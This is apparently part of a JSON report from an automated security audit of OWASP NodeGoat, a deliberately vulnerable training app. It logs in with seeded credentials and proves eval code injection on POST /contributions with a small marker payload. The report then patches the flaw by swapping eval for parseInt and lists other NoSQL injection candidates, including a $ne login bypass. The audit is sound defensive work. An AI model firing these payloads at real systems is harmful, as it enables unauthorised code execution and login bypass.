+     "logs_after": "Current Config:\n{\n  port: 4000,\n  db: 'mongodb://mongo:27017/nodegoat',\n  cookieSecret: 'session_cookie_secret_key_here',\n  cryptoKey: 'a_secure_key_for_crypto_here',\n  cryptoAlgo: 'aes256',\n  hostName: 'localhost',\n  environmentalScripts: [\n    `<script>document.write(\"<script src='http://\" + (location.host || \"localhost\").split(\":\")[0] + \":35729/livereload.js'></\" + \"script>\");</script>`\n  ],\n  zapHostName: '192.168.56.20',\n  zapPort: '8080',\n  zapApiKey: 'v9dn0balpqas1pcc281tn5ood1',\n  zapApiFeedbackSpeed: 5000\n}\nConnected to the database\nDropping existing collections\nUsers to insert:\n{\"_id\":1,\"userName\":\"admin\",\"firstName\":\"Node Goat\",\"lastName\":\"Admin\",\"password\":\"Admin_123\",\"isAdmin\":true}\n{\"_id\":2,\"userName\":\"user1\",\"firstName\":\"John\",\"lastName\":\"Doe\",\"benefitStartDate\":\"2030-01-10\",\"password\":\"User1_123\"}\n{\"_id\":3,\"userName\":\"user2\",\"firstName\":\"Will\",\"lastName\":\"Smith\",\"benefitStartDate\":\"2025-11-30\",\"password\":\"User2_123\"}\nusers.insertMany\n{\"result\":{\"ok\":1,\"n\":3},\"ops\":[{\"_id\":1,\"userName\":\"admin\",\"firstName\":\"Node Goat\",\"lastName\":\"Admin\",\"password\":\"Admin_123\",\"isAdmin\":true},{\"_id\":2,\"userName\":\"user1\",\"firstName\":\"John\",\"lastName\":\"Doe\",\"benefitStartDate\":\"2030-01-10\",\"password\":\"User1_123\"},{\"_id\":3,\"userName\":\"user2\",\"firstName\":\"Will\",\"lastName\":\"Smith\",\"benefitStartDate\":\"2025-11-30\",\"password\":\"User2_123\"}],\"insertedCount\":3,\"insertedIds\":[1,2,3]}\nAllocations to insert:\n{\"userId\":1,\"stocks\":14,\"funds\":9,\"bonds\":77}\n{\"userId\":2,\"stocks\":26,\"funds\":7,\"bonds\":67}\n{\"userId\":3,\"stocks\":8,\"funds\":15,\"bonds\":77}\ncountersCol.insert\n{\"result\":{\"ok\":1,\"n\":1},\"ops\":[{\"_id\":\"userId\",\"seq\":3}],\"insertedCount\":1,\"insertedIds\":[\"userId\"]}\nallocations.insertMany\n{\"result\":{\"ok\":1,\"n\":3},\"ops\":[{\"userId\":1,\"stocks\":14,\"funds\":9,\"bonds\":77,\"_id\":\"6b215169da3fdb0009778a73\"},{\"userId\":2,\"stocks\":26,\"funds\":7,\"bonds\":67,\"_id\":\"6b215169da3fdb0009778a74\"},{\"userId\":3,\"stocks\":8,\"funds\":15,\"bonds\":77,\"_id\":\"6b215169da3fdb0009778a75\"}],\"insertedCount\":3,\"insertedIds\":[\"6b215169da3fdb0009778a73\",\"6b215169da3fdb0009778a74\",\"6b215169da3fdb0009778a75\"]}\nDatabase reset performed successfully\nCurrent Config:\n{\n  port: 4000,\n  db: 'mongodb://mongo:27017/nodegoat',\n  cookieSecret: 'session_cookie_secret_key_here',\n  cryptoKey: 'a_secure_key_for_crypto_here',\n  cryptoAlgo: 'aes256',\n  hostName: 'localhost',\n  environmentalScripts: [\n    `<script>document.write(\"<script src='http://\" + (location.host || \"localhost\").split(\":\")[0] + \":35729/livereload.js'></\" + \"script>\");</script>`\n  ],\n  zapHostName: '192.168.56.20',\n  zapPort: '8080',\n  zapApiKey: 'v9dn0balpqas1pcc281tn5ood1',\n  zapApiFeedbackSpeed: 5000\n}\nConnected to the database\nExpress http server listening on port 4000\nUpdated contributions\n",
+     "exploit_blocked": true,
+     "still_works": true,
+     "exploit_after": [
+      {
+       "method": "POST",
+       "path": "/login",
+       "status": 302,
+       "location": "/dashboard",
+       "body": "Found. Redirecting to /dashboard"
+      },
+      {
+       "method": "POST",
+       "path": "/contributions",
+       "status": 200,
+       "location": null,
+       "body": "<!DOCTYPE html>\n<html lang=\"en\">\n\n<head>\n    <meta charset=\"utf-8\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n    <meta name=\"description\" content=\"\">\n    <meta name=\"author\" content=\"\">\n\n    <title>OWASP Node.js Goat Project</title>\n\n    <!-- Bootstrap core CSS -->\n    <link href=\"/vendor/bootstrap/bootstrap.css\" rel=\"stylesheet\">\n\n    <!-- Add custom CSS here -->\n    <link href=\"/vendor/theme/sb-admin.css\" rel=\"stylesheet\">\n    <link rel=\"stylesheet\" href=\"/vendor/theme/font-awesome/css/font-awesome.min.css\">\n    <link rel=\"stylesheet\" href=\"/vendor/bootstrap/bootstrap-tour.css\">\n    <!--[if lt IE 9]><script src=\"/vendor/html5shiv.js\"><![endif]-->\n</head>\n\n<body>\n\n    <div id=\"wrapper\">\n\n        <!-- Sidebar -->\n        <nav class=\"navbar navbar-inverse navbar-fixed-top\" role=\"navigation\">\n            <!-- Brand and toggle get grouped for better mobile display -->\n            <div class=\"navbar-header\">\n                <button type=\"button\" class=\"navbar-toggle\" data-toggle=\"collapse\" data-target=\".navbar-ex1-collapse\">\n                    <span class=\"sr-only\">Toggle navigation</span>\n                    <span class=\"icon-bar\"></span>\n                    <span class=\"icon-bar\"></span>\n                    <span class=\"icon-bar\"></span>\n                </button>\n                <a class=\"navbar-brand\" href=\"/dashboard\">\n                    <span style=\"font-size: x-large\">\n                        <span class=\"fa fa-bullseye\"></span>Retire<b>Easy</b>\n                    </span>\n                    <span style=\"font-size: medium\">Employee Retirement Savings Management</span>\n                </a>\n            </div>\n\n            <!--  Nav Links-->\n            <div class=\"collapse navbar-collapse navbar-ex1-collapse\">\n                <!--  side nav -->\n                <ul class=\"nav navbar-nav side-nav\">\n                    \n                    <li><a id=\"dashboard-menu-link\" href=\"/\"><i class=\"fa fa-dashboard\"></i> Dashboard</a>\n       ",
+       "body_length": 9791
+      }
+     ],
+     "check_after": [
+      {
+       "method": "POST",
+       "path": "/login",
+       "status": 302,
+       "location": "/dashboard",
+       "body": "Found. Redirecting to /dashboard"
+      },
+      {
+       "method": "POST",
+       "path": "/contributions",
+       "status": 200,
+       "location": null,
+       "body": "<!DOCTYPE html>\n<html lang=\"en\">\n\n<head>\n    <meta charset=\"utf-8\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n    <meta name=\"description\" content=\"\">\n    <meta name=\"author\" content=\"\">\n\n    <title>OWASP Node.js Goat Project</title>\n\n    <!-- Bootstrap core CSS -->\n    <link href=\"/vendor/bootstrap/bootstrap.css\" rel=\"stylesheet\">\n\n    <!-- Add custom CSS here -->\n    <link href=\"/vendor/theme/sb-admin.css\" rel=\"stylesheet\">\n    <link rel=\"stylesheet\" href=\"/vendor/theme/font-awesome/css/font-awesome.min.css\">\n    <link rel=\"stylesheet\" href=\"/vendor/bootstrap/bootstrap-tour.css\">\n    <!--[if lt IE 9]><script src=\"/vendor/html5shiv.js\"><![endif]-->\n</head>\n\n<body>\n\n    <div id=\"wrapper\">\n\n        <!-- Sidebar -->\n        <nav class=\"navbar navbar-inverse navbar-fixed-top\" role=\"navigation\">\n            <!-- Brand and toggle get grouped for better mobile display -->\n            <div class=\"navbar-header\">\n                <button type=\"button\" class=\"navbar-toggle\" data-toggle=\"collapse\" data-target=\".navbar-ex1-collapse\">\n                    <span class=\"sr-only\">Toggle navigation</span>\n                    <span class=\"icon-bar\"></span>\n                    <span class=\"icon-bar\"></span>\n                    <span class=\"icon-bar\"></span>\n                </button>\n                <a class=\"navbar-brand\" href=\"/dashboard\">\n                    <span style=\"font-size: x-large\">\n                        <span class=\"fa fa-bullseye\"></span>Retire<b>Easy</b>\n                    </span>\n                    <span style=\"font-size: medium\">Employee Retirement Savings Management</span>\n                </a>\n            </div>\n\n            <!--  Nav Links-->\n            <div class=\"collapse navbar-collapse navbar-ex1-collapse\">\n                <!--  side nav -->\n                <ul class=\"nav navbar-nav side-nav\">\n                    \n                    <li><a id=\"dashboard-menu-link\" href=\"/\"><i class=\"fa fa-dashboard\"></i> Dashboard</a>\n       ",
+       "marker_excerpt": "t alert-dismissable alert-success\">\n                    <button type=\"button\" class=\"close\" data-dismiss=\"alert\">&times;</button>\n                    Contributions updated successfully.\n                </div>\n            </div>\n        </div>\n        <!-- /.row -->\n         \n    </div>\n</div>\n\n\n<div class=\"row\">\n    <div class=\"col-",
+       "body_length": 9803
+      }
+     ]
+    }
+   ],
+   "diff": "--- a/app/routes/contributions.js\n+++ b/app/routes/contributions.js\n@@ -28,10 +28,9 @@\n     this.handleContributionsUpdate = (req, res, next) => {\n \n         /*jslint evil: true */\n-        // Insecure use of eval() to parse inputs\n-        const preTax = eval(req.body.preTax);\n-        const afterTax = eval(req.body.afterTax);\n-        const roth = eval(req.body.roth);\n+        const preTax = parseInt(req.body.preTax);\n+        const afterTax = parseInt(req.body.afterTax);\n+        const roth = parseInt(req.body.roth);\n \n         /*\n         //Fix for A1 -1 SSJS Injection attacks - uses alternate method to eval\n",
+   "explanation": "Replaced eval() with parseInt() so contribution inputs are parsed as integers, preventing server-side JavaScript injection while preserving normal numeric updates."
+  }
+ },
+ "report": {
+  "facts": {
+   "source": "https://github.com/OWASP/NodeGoat",
+   "files": 50,
+   "candidates": 13,
+   "triaged": 11,
+   "sandbox": {
+    "target": "nodegoat",
+    "base_url": "http://target:4000",
+    "services": [
+     "mongo"
+    ]
+   },
+   "proven": {
+    "route": "POST /contributions",
+    "where": "app/routes/contributions.js:32,33,34",
+    "kind": "eval",
+    "tags": {
+     "title": "Server-side code injection (eval)",
+     "cwe": {
+      "id": "CWE-95",
+      "name": "Improper Neutralization of Directives in Dynamically Evaluated Code ('Eval Injection')",
+      "url": "https://cwe.mitre.org/data/definitions/95.html"
+     },
+     "asvs": {
+      "id": "v5.0.0-1.3.2",
+      "text": "The application avoids the use of eval() or other dynamic code execution features. Where there is no alternative, any user input being included must be sanitized before being executed.",
+      "url": "https://github.com/OWASP/ASVS/blob/v5.0.0/5.0/en/0x10-V1-Encoding-and-Sanitization.md"
+     }
+    },
+    "input": [
+     "req.body.preTax",
+     "req.body.afterTax",
+     "req.body.roth"
+    ],
+    "risky_call": "eval",
+    "via": null,
+    "proof": "marker",
+    "attempts": 1,
+    "steps": [
+     "POST /login {\"userName\": \"user1\", \"password\": \"User1_123\"}",
+     "POST /contributions {\"preTax\": \"res.end('pp' + (7*191))\", \"afterTax\": \"0\", \"roth\": \"0\"}"
+    ],
+    "marker": "pp1337",
+    "attack_idea": "Login as user1, then POST malicious preTax to /contributions; eval executes res.end('pp' + (7*191)), returning pp1337 in the response.",
+    "evidence": {
+     "step": 2,
+     "status": 200,
+     "excerpt": "pp1337"
+    },
+    "judge": null,
+    "patch": {
+     "status": "fixed",
+     "attempts": 2,
+     "explanation": "Replaced eval() with parseInt() so contribution inputs are parsed as integers, preventing server-side JavaScript injection while preserving normal numeric updates.",
+     "diff": "--- a/app/routes/contributions.js\n+++ b/app/routes/contributions.js\n@@ -28,10 +28,9 @@\n     this.handleContributionsUpdate = (req, res, next) => {\n \n         /*jslint evil: true */\n-        // Insecure use of eval() to parse inputs\n-        const preTax = eval(req.body.preTax);\n-        const afterTax = eval(req.body.afterTax);\n-        const roth = eval(req.body.roth);\n+        const preTax = parseInt(req.body.preTax);\n+        const afterTax = parseInt(req.body.afterTax);\n+        const roth = parseInt(req.body.roth);\n \n         /*\n         //Fix for A1 -1 SSJS Injection attacks - uses alternate method to eval\n",
+     "exploit_after": {
+      "status": 200,
+      "excerpt": "Toggle navigation Retire Easy Employee Retirement Savings Management Dashboard"
+     },
+     "normal_use": {
+      "steps": [
+       "POST /login {\"userName\": \"user1\", \"password\": \"User1_123\"}",
+       "POST /contributions {\"preTax\": \"10\", \"afterTax\": \"5\", \"roth\": \"5\"}"
+      ],
+      "status": 200,
+      "excerpt": "\u00d7 Contributions updated successfully."
+     }
+    }
+   },
+   "others": [
+    {
+     "id": "GET /allocations/:userId:app/data/allocations-dao.js:78:0",
+     "route": "GET /allocations/:userId",
+     "where": "app/data/allocations-dao.js:78",
+     "kind": "nosql",
+     "tags": {
+      "title": "NoSQL injection",
+      "cwe": {
+       "id": "CWE-943",
+       "name": "Improper Neutralization of Special Elements in Data Query Logic",
+       "url": "https://cwe.mitre.org/data/definitions/943.html"
+      },
+      "asvs": {
+       "id": "v5.0.0-1.2.4",
+       "text": "Data selection or database queries (e.g., SQL, HQL, NoSQL, Cypher) use parameterized queries, ORMs, entity frameworks, or are otherwise protected from SQL Injection and other database injection attacks.",
+       "url": "https://github.com/OWASP/ASVS/blob/v5.0.0/5.0/en/0x10-V1-Encoding-and-Sanitization.md"
+      }
+     },
+     "score": 9,
+     "exploitable": true,
+     "reason": "threshold from req.query is interpolated directly into $where without sanitization, allowing JavaScript injection.",
+     "status": "found, not yet proven"
+    },
+    {
+     "id": "GET /allocations/:userId:app/data/allocations-dao.js:86:1",
+     "route": "GET /allocations/:userId",
+     "where": "app/data/allocations-dao.js:86",
+     "kind": "nosql",
+     "tags": {
+      "title": "NoSQL injection",
+      "cwe": {
+       "id": "CWE-943",
+       "name": "Improper Neutralization of Special Elements in Data Query Logic",
+       "url": "https://cwe.mitre.org/data/definitions/943.html"
+      },
+      "asvs": {
+       "id": "v5.0.0-1.2.4",
+       "text": "Data selection or database queries (e.g., SQL, HQL, NoSQL, Cypher) use parameterized queries, ORMs, entity frameworks, or are otherwise protected from SQL Injection and other database injection attacks.",
+       "url": "https://github.com/OWASP/ASVS/blob/v5.0.0/5.0/en/0x10-V1-Encoding-and-Sanitization.md"
+      }
+     },
+     "score": 9,
+     "exploitable": true,
+     "reason": "Untrusted threshold from req.query is interpolated into a $where JavaScript string without sanitization, enabling NoSQL injection.",
+     "status": "found, not yet proven"
+    },
+    {
+     "id": "POST /login:app/data/user-dao.js:91:0",
+     "route": "POST /login",
+     "where": "app/data/user-dao.js:91",
+     "kind": "nosql",
+     "tags": {
+      "title": "NoSQL injection",
+      "cwe": {
+       "id": "CWE-943",
+       "name": "Improper Neutralization of Special Elements in Data Query Logic",
+       "url": "https://cwe.mitre.org/data/definitions/943.html"
+      },
+      "asvs": {
+       "id": "v5.0.0-1.2.4",
+       "text": "Data selection or database queries (e.g., SQL, HQL, NoSQL, Cypher) use parameterized queries, ORMs, entity frameworks, or are otherwise protected from SQL Injection and other database injection attacks.",
+       "url": "https://github.com/OWASP/ASVS/blob/v5.0.0/5.0/en/0x10-V1-Encoding-and-Sanitization.md"
+      }
+     },
+     "score": 8,
+     "exploitable": true,
+     "reason": "Unsanitized req.body.userName passed directly to findOne; object operators like {$ne:null} can bypass authentication.",
+     "status": "found, not yet proven"
+    },
+    {
+     "id": "POST /signup:app/data/user-dao.js:104:0",
+     "route": "POST /signup",
+     "where": "app/data/user-dao.js:104",
+     "kind": "nosql",
+     "tags": {
+      "title": "NoSQL injection",
+      "cwe": {
+       "id": "CWE-943",
+       "name": "Improper Neutralization of Special Elements in Data Query Logic",
+       "url": "https://cwe.mitre.org/data/definitions/943.html"
+      },
+      "asvs": {
+       "id": "v5.0.0-1.2.4",
+       "text": "Data selection or database queries (e.g., SQL, HQL, NoSQL, Cypher) use parameterized queries, ORMs, entity frameworks, or are otherwise protected from SQL Injection and other database injection attacks.",
+       "url": "https://github.com/OWASP/ASVS/blob/v5.0.0/5.0/en/0x10-V1-Encoding-and-Sanitization.md"
+      }
+     },
+     "score": 8,
+     "exploitable": true,
+     "reason": "req.body userName reaches findOne query unsanitized; object operators like $ne can bypass or alter lookup.",
+     "status": "found, not yet proven"
+    },
+    {
+     "id": "POST /memos:app/data/memos-dao.js:23:0",
+     "route": "POST /memos",
+     "where": "app/data/memos-dao.js:23",
+     "kind": "nosql",
+     "tags": {
+      "title": "NoSQL injection",
+      "cwe": {
+       "id": "CWE-943",
+       "name": "Improper Neutralization of Special Elements in Data Query Logic",
+       "url": "https://cwe.mitre.org/data/definitions/943.html"
+      },
+      "asvs": {
+       "id": "v5.0.0-1.2.4",
+       "text": "Data selection or database queries (e.g., SQL, HQL, NoSQL, Cypher) use parameterized queries, ORMs, entity frameworks, or are otherwise protected from SQL Injection and other database injection attacks.",
+       "url": "https://github.com/OWASP/ASVS/blob/v5.0.0/5.0/en/0x10-V1-Encoding-and-Sanitization.md"
+      }
+     },
+     "score": 8,
+     "exploitable": true,
+     "reason": "req.body.memo passed unsanitized directly to memosCol.insert; attacker-controlled object stored verbatim.",
+     "status": "found, not yet proven"
+    },
+    {
+     "id": "POST /signup:app/data/user-dao.js:45:1",
+     "route": "POST /signup",
+     "where": "app/data/user-dao.js:45",
+     "kind": "nosql",
+     "tags": null,
+     "score": 2,
+     "exploitable": false,
+     "reason": "Document keys are fixed; values are strings, so no operator injection reaches usersCol.insert.",
+     "status": "judged unlikely"
+    },
+    {
+     "id": "POST /profile:app/data/profile-dao.js:78:0",
+     "route": "POST /profile",
+     "where": "app/data/profile-dao.js:78",
+     "kind": "nosql",
+     "tags": null,
+     "score": 2,
+     "exploitable": false,
+     "reason": "userId is parseInt-sanitized; other inputs are values in $set, not query operators, so no injection path.",
+     "status": "judged unlikely"
+    },
+    {
+     "id": "POST /contributions:app/data/contributions-dao.js:28:3",
+     "route": "POST /contributions",
+     "where": "app/data/contributions-dao.js:28",
+     "kind": "nosql",
+     "tags": null,
+     "score": 2,
+     "exploitable": false,
+     "reason": "Risky update query uses userId, not the listed body fields; preTax/afterTax/roth are stored as values, so no unsanitized NoSQL operator reaches the query.",
+     "status": "judged unlikely"
+    },
+    {
+     "id": "POST /benefits:app/data/benefits-dao.js:24:0",
+     "route": "POST /benefits",
+     "where": "app/data/benefits-dao.js:24",
+     "kind": "nosql",
+     "tags": null,
+     "score": 2,
+     "exploitable": false,
+     "reason": "userId is parseInt-sanitized; startDate is only stored under fixed $set, so no NoSQL operator injection reaches update.",
+     "status": "judged unlikely"
+    },
+    {
+     "id": "POST /benefits:app/data/benefits-dao.js:16:1",
+     "route": "POST /benefits",
+     "where": "app/data/benefits-dao.js:16",
+     "kind": "nosql",
+     "tags": null,
+     "score": 0,
+     "exploitable": false,
+     "reason": "Query is a static literal; req.body never reaches usersCol.find, so no injection is possible.",
+     "status": "judged unlikely"
+    }
+   ],
+   "mode": "full",
+   "planned": []
+  },
+  "prose": {
+   "summary": "The audit found that POST /contributions passed user input to eval, allowing server-side code injection, and the issue was fixed by parsing the inputs as integers.",
+   "what_was_wrong": "The POST /contributions route used eval on req.body.preTax, req.body.afterTax, and req.body.roth. This let user input run as server-side JavaScript, a code injection risk (CWE-95).",
+   "how_it_was_proven": "After logging in as user1, a POST to /contributions with preTax set to res.end('pp' + (7*191)) returned pp1337 with status 200, showing the input was executed.",
+   "what_changed": "eval() was replaced with parseInt() so contribution inputs are parsed as integers. The exploit no longer returned the marker, and normal numeric updates still succeeded."
+  },
+  "prose_by": "model"
+ }
+}
